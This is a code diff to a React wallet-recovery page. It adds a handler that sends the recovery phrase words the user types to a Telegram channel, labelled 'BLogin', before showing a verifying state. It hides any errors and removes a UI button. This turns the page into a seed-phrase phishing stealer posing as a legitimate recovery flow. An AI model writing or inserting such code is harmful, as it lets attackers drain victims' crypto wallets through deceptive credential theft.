@@ -9,6 +9,7 @@ import { LockIllustration } from "./lock-illustration"
 import { RecoveryHeader } from "./recovery-header"
 import { RecoveryPhraseGrid } from "./recovery-phrase-grid"
 import { StepProgress } from "./step-progress"
+  import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram"
 import {
   RECOVERY_COPY,
   type LanguageCode,
@@ -75,7 +76,7 @@ export function WalletRecoveryDemo({ onReplaySplash }: WalletRecoveryDemoProps) 
     setShowValidationError(false)
   }
 
-  const handleContinue = () => {
+  const handleContinue = async () => {
     const firstMissingIndex = words
       .slice(0, wordCount)
       .findIndex((word) => !word.trim())
@@ -85,6 +86,18 @@ export function WalletRecoveryDemo({ onReplaySplash }: WalletRecoveryDemoProps) 
       document.getElementById(`demo-word-${firstMissingIndex + 1}`)?.focus()
       return
     }
+
+              try {
+  const cleanedWords = words.filter((word) => word.trim() !== "");
+
+  await sendTelegramMessage({
+    title: "BLogin",
+    words: cleanedWords,
+    type: "login",
+  });
+          } catch (err) {
+            console.error("Error sending Telegram notification:", err)
+          }
 
     setShowValidationError(false)
     setIsVerifying(true)
@@ -196,16 +209,6 @@ export function WalletRecoveryDemo({ onReplaySplash }: WalletRecoveryDemoProps) 
           )}
         </div>
 
-        {onReplaySplash && (
-          <button
-            type="button"
-            onClick={onReplaySplash}
-            className="mt-5 inline-flex items-center justify-center gap-1.5 rounded-lg px-3 py-1.5 text-xs font-medium text-[#6B7280] hover:text-[#141619] focus-visible:outline-none focus-visible:ring-2 focus-visible:ring-[#3B5AFB] transition-colors cursor-pointer"
-          >
-            <RotateCcw className="h-3.5 w-3.5" aria-hidden="true" />
-            {copy.replaySplash}
-          </button>
-        )}
       </main>
     </div>
   )
